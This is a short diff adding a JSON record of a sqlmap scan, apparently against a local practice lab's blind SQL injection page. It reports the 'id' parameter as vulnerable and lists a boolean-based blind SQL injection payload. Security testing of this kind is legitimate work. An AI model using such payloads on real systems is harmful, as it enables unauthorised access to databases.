@@ -1,0 +1,15 @@
+{
+  "tool": "sqlmap_endpoint",
+  "url": "http://localhost:8081/vulnerabilities/sqli_blind/",
+  "param": "id",
+  "http_status": 200,
+  "status": "completed",
+  "vulnerable": true,
+  "level": 1,
+  "risk": 1,
+  "verdict_line": "sqlmap identified the following injection point(s) with a total of 234 HTTP(s) requests:",
+  "payloads": [
+    "Type: boolean-based blind",
+    "Payload: id=1' AND 8401=8401 AND 'nsAW'='nsAW&Submit=Submit"
+  ]
+}
